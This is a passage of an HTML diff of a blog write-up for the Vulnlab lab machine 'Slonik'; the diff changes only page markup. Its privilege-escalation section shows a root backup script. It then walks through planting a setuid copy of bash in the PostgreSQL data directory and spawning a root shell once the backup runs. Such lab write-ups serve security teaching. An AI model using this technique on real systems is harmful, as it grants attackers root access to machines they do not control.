+2023/11/02 13:03:03 CMD: UID=0     PID=1200   | /bin/bash /usr/bin/backup</pre></div></figure>
 
 <h3 id="Analyzing-the-backup-script"><a href="#Analyzing-the-backup-script" class="headerlink" title="Analyzing the backup script"></a>Analyzing the backup script</h3><p>The script backs up the database with <code class="nb">pg_basebackup</code> and then zips it</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">#!/bin/bash</span><br><span class="line"></span><br><span class="line">date=$(/usr/bin/date +&quot;%FT%H%M&quot;)</span><br><span class="line">/usr/bin/rm -rf /opt/backups/current/*</span><br><span class="line">/usr/bin/pg_basebackup -h /var/run/postgresql -U postgres -D /opt/backups/current/</span><br><span class="line">/usr/bin/zip -r &quot;/var/backups/archive-$date.zip&quot; /opt/backups/current/</span><br><span class="line"></span><br><span class="line">count=$(/usr/bin/find &quot;/var/backups/&quot; -maxdepth 1 -type f -o -type d | /usr/bin/wc -l)</span><br><span class="line">if [ &quot;$count&quot; -gt 10 ]; then</span><br><span class="line">  /usr/bin/rm -rf /var/backups/*</span><br><span class="line">fi</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>#!/bin/bash
+
+date=$(/usr/bin/date +&quot;%FT%H%M&quot;)
+/usr/bin/rm -rf /opt/backups/current/*
+/usr/bin/pg_basebackup -h /var/run/postgresql -U postgres -D /opt/backups/current/
+/usr/bin/zip -r &quot;/var/backups/archive-$date.zip&quot; /opt/backups/current/
+
+count=$(/usr/bin/find &quot;/var/backups/&quot; -maxdepth 1 -type f -o -type d | /usr/bin/wc -l)
+if [ &quot;$count&quot; -gt 10 ]; then
+  /usr/bin/rm -rf /var/backups/*
+fi</pre></div></figure>
 <p>This bash script performs a series of operations:<br>Initially, it removes the content of the <code>/opt/backups/current/</code> directory. Following this, it runs <code class="nb">pg_basebackup</code>, a tool designed for creating base backups of PostgreSQL database. This tool establishes a connection to the database hosted on <code>/var/run/postgresql</code>, operating as the <code class="nb">postgres</code> user. The backup is then stored in the <code>/opt/backups/current/</code> directory. Finally, the script proceeds to create a compressed ZIP file of the current backup.</p>
 <h3 id="Attack-Strategy"><a href="#Attack-Strategy" class="headerlink" title="Attack Strategy"></a>Attack Strategy</h3><p>Since the backup script is running as root and the default path of the DB which is being backed up is under <code>/var/lib/postgresql/14/main</code></p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>ls</span><br><span class="line is-out">PG_VERSION  global	  pg_dynshmem  pg_multixact  pg_replslot  pg_snapshots	pg_stat_tmp  pg_tblspc	  pg_wal   postgresql.auto.conf  postmaster.pid</span><br><span class="line is-out">base	    pg_commit_ts  pg_logical   pg_notify     pg_serial	  pg_stat	pg_subtrans  pg_twophase  pg_xact  postmaster.opts</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>ls</span>
+PG_VERSION  global	  pg_dynshmem  pg_multixact  pg_replslot  pg_snapshots	pg_stat_tmp  pg_tblspc	  pg_wal   postgresql.auto.conf  postmaster.pid
+base	    pg_commit_ts  pg_logical   pg_notify     pg_serial	  pg_stat	pg_subtrans  pg_twophase  pg_xact  postmaster.opts</pre></div></figure>
 <p>and since everything in the backup will be owned by root, we can write files in <code>/var/lib/postgresql/14/main</code> which is owned by our user (postgres) and then root will write those files in <code>/opt/backups/current/</code> which is owned by him.</p>
 <h3 id="Attack-Execution"><a href="#Attack-Execution" class="headerlink" title="Attack Execution"></a>Attack Execution</h3><p>Let’s copy bash to <code class="nb">~/14/main</code> and give it the setuid bit</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>cp /bin/bash mybash</span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>chmod u+s mybash</span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>ls</span><br><span class="line is-out">PG_VERSION  global  pg_commit_ts  pg_logical	pg_notify    pg_serial	   pg_stat	pg_subtrans  pg_twophase  pg_xact		postmaster.opts</span><br><span class="line is-out">base	    mybash  pg_dynshmem   pg_multixact	pg_replslot  pg_snapshots  pg_stat_tmp	pg_tblspc    pg_wal	  postgresql.auto.conf	postmaster.pid</span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>ls -lah</span><br><span class="line is-out">total 1.5M</span><br><span class="line is-out">...</span><br><span class="line is-out">-rwsr-xr-x  1 postgres postgres 1.4M Nov  2 13:22 mybash</span><br><span class="line is-out">...</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>cp /bin/bash mybash</span>
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>chmod u+s mybash</span>
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>ls</span>
+PG_VERSION  global  pg_commit_ts  pg_logical	pg_notify    pg_serial	   pg_stat	pg_subtrans  pg_twophase  pg_xact		postmaster.opts
+base	    mybash  pg_dynshmem   pg_multixact	pg_replslot  pg_snapshots  pg_stat_tmp	pg_tblspc    pg_wal	  postgresql.auto.conf	postmaster.pid
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>ls -lah</span>
+total 1.5M
+...
+-rwsr-xr-x  1 postgres postgres 1.4M Nov  2 13:22 mybash
+...</pre></div></figure>
 
 <p>Now all we have to do is to wait a little bit until the backup script executes and we should have <code class="nb">mybash</code> under <code>/opt/backups/current/</code> as you can see here</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>ls -lah /opt/backups/current/</span><br><span class="line is-out">total 1.6M</span><br><span class="line is-out">...</span><br><span class="line is-out">-rwsr-xr-x  1 root root 1.4M Nov  2 13:23 mybash</span><br><span class="line is-out">...</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>ls -lah /opt/backups/current/</span>
+total 1.6M
+...
+-rwsr-xr-x  1 root root 1.4M Nov  2 13:23 mybash
+...</pre></div></figure>
 <p><code class="nb">mybash</code> is owned by root and have the setuid bit so we can simply spawn a root shell</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>/opt/backups/current/mybash -p</span><br><span class="line is-out">mybash-5.1# whoami</span><br><span class="line is-out">root</span><br><span class="line is-out">mybash-5.1# cat /root/root.txt</span><br><span class="line is-out">VL&#123;REDACTED&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">postgres@slonik:~/14/main$ </span>/opt/backups/current/mybash -p</span>
+mybash-5.1# whoami
+root
+mybash-5.1# cat /root/root.txt
+VL&#123;REDACTED&#125;</pre></div></figure>
 
 <p>That concludes the box. I hope you learned something new 🐱</p>
 
-      </div>
-
-      <footer class="post-foot">
-        
-          <ul class="chips chips-lg"><li><a href="/tags/vulnlab/">#vulnlab</a></li><li><a href="/tags/linux/">#linux</a></li><li><a href="/tags/nfs/">#nfs</a></li><li><a href="/tags/postgresql/">#postgresql</a></li></ul>
-        
-
-        
-
-        
-          <nav class="adjacent" aria-label="More posts">
-            
-            
-              <a class="adjacent-link" href="/Job-Vulnlab/" rel="prev" style="--h: 298">
-                <span class="adjacent-dir"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m12 19-7-7 7-7" /><path d="M19 12H5" /></svg> Older</span>
-                <span class="adjacent-title">Job - Vulnlab</span>
-              </a>
-            
-            
-              <a class="adjacent-link is-next" href="/Bamboo-Vulnlab/" rel="next" style="--h: 195">
-                <span class="adjacent-dir">Newer <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12h14" /><path d="m12 5 7 7-7 7" /></svg></span>
-                <span class="adjacent-title">Bamboo - Vulnlab</span>
-              </a>
-            
-          </nav>
-        
-
-        
-          <section class="related">
-            <h2 class="section-label">Keep reading</h2>
-            <div class="related-grid">
-              
-                <a class="related-card" href="/Bamboo-Vulnlab/" style="--h: 195">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/bamboo-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Bamboo - Vulnlab</span>
-                  <time datetime="2023-12-14T20:44:27.000Z">Dec 14, 2023</time>
-                </a>
-              
-                <a class="related-card" href="/Pwning-Reflection-Using-NTLM-Reflection/" style="--h: 254">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/pwning-reflection-using-ntlm-reflection-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Pwning Reflection Using NTLM Reflection</span>
-                  <time datetime="2025-06-15T16:22:03.000Z">Jun 15, 2025</time>
-                </a>
-              
-                <a class="related-card" href="/Shibuya-Vulnlab/" style="--h: 194">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/shibuya-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Shibuya - Vulnlab</span>
-                  <time datetime="2025-04-07T22:25:48.000Z">Apr 7, 2025</time>
-                </a>
-              
-            </div>
-          </section>
-        
-
-        
-
-      </footer>
     </div>
 
-    
+    <footer class="post-foot">
       
-      <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="On this page"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
-      <div class="toc-backdrop" data-toc-close></div>
-      <div class="post-side" id="toc" data-toc-panel>
-        <nav class="toc-box" data-toc aria-label="On this page">
-          <div class="toc-head">
-            <p class="section-label"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg> On this page</p>
-            <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
-          </div>
-          <div class="toc-scroll" data-toc-scroll>
-            <div class="toc-inner" data-toc-inner>
-              <div class="toc-track" aria-hidden="true"><span data-toc-bar></span></div>
-              <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#Enumeration"><span class="toc-text">Enumeration</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#NMAP"><span class="toc-text">NMAP</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#NFS"><span class="toc-text">NFS</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Shell-as-Postgres"><span class="toc-text">Shell as Postgres</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#PrivEsc"><span class="toc-text">PrivEsc</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Analyzing-the-backup-script"><span class="toc-text">Analyzing the backup script</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Attack-Strategy"><span class="toc-text">Attack Strategy</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Attack-Execution"><span class="toc-text">Attack Execution</span></a></li></ol></li></ol>
-            </div>
-          </div>
+        <ul class="post-tags" aria-label="Tags"><li><a href="/tags/vulnlab/">#vulnlab</a></li><li><a href="/tags/linux/">#linux</a></li><li><a href="/tags/nfs/">#nfs</a></li><li><a href="/tags/postgresql/">#postgresql</a></li></ul>
+      
+
+      
+        <nav class="adjacent" aria-label="More posts">
+          
+          <a href="/Job-Vulnlab/" rel="prev"><small>Older</small><span>Job - Vulnlab</span></a>
+          <a class="is-next" href="/Bamboo-Vulnlab/" rel="next"><small>Newer</small><span>Bamboo - Vulnlab</span></a>
         </nav>
-      </div>
-    
+      
+
+      
+        <section class="related">
+          <h2>Keep reading</h2>
+          <ul><li><a href="/Bamboo-Vulnlab/">Bamboo - Vulnlab</a><time datetime="2023-12-14T20:44:27.000Z">Dec 2023</time></li><li><a href="/Pwning-Reflection-Using-NTLM-Reflection/">Pwning Reflection Using NTLM Reflection</a><time datetime="2025-06-15T16:22:03.000Z">Jun 2025</time></li><li><a href="/Shibuya-Vulnlab/">Shibuya - Vulnlab</a><time datetime="2025-04-07T22:25:48.000Z">Apr 2025</time></li></ul>
+        </section>
+      
+
+      
+
+    </footer>
   </div>
+
+  
+    
+    <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="Contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
+    <div class="toc-backdrop" data-toc-close></div>
+    <div class="post-side" id="toc" data-toc-panel>
+      <nav class="toc-box" data-toc aria-label="Contents">
+        <div class="toc-head">
+          <p>Contents</p>
+          <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
+        </div>
+        <div class="toc-scroll" data-toc-scroll><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#Enumeration"><span class="toc-text">Enumeration</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#NMAP"><span class="toc-text">NMAP</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#NFS"><span class="toc-text">NFS</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Shell-as-Postgres"><span class="toc-text">Shell as Postgres</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#PrivEsc"><span class="toc-text">PrivEsc</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Analyzing-the-backup-script"><span class="toc-text">Analyzing the backup script</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Attack-Strategy"><span class="toc-text">Attack Strategy</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Attack-Execution"><span class="toc-text">Attack Execution</span></a></li></ol></li></ol></div>
+      </nav>
+    </div>
+  
 </article>
 
   </main>
   
 <footer class="site-footer">
-  <div class="footer-inner">
-    <div class="footer-brand">
-      
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-f" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-f)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
-      <p>&copy; 2023–2027 serioton</p>
-    </div>
-    <p class="footer-text">Posts are shared under <a target="_blank" href="https://creativecommons.org/licenses/by-nc-sa/4.0/" rel="license noopener noopener">CC BY-NC-SA 4.0</a></p>
+  <div class="wrap">
+    <p>&copy; 2023–2027 serioton</p>
+    
   </div>
 </footer>
-<button class="to-top" type="button" data-to-top aria-label="Back to top">
-  <svg class="to-top-ring" viewBox="0 0 40 40" aria-hidden="true"><circle cx="20" cy="20" r="18"/><circle class="to-top-fill" cx="20" cy="20" r="18" data-top-ring/></svg>
-  <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg>
-</button>
+<button class="to-top" type="button" data-to-top aria-label="Back to top"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg></button>
 
   <div class="search" data-search hidden
      data-index="/search.json"
@@ -411,7 +596,7 @@
 </div>
 
   
-<script src="/js/morpho.js" defer></script>
+<script src="/js/sumi.js" defer></script>
 
 
 
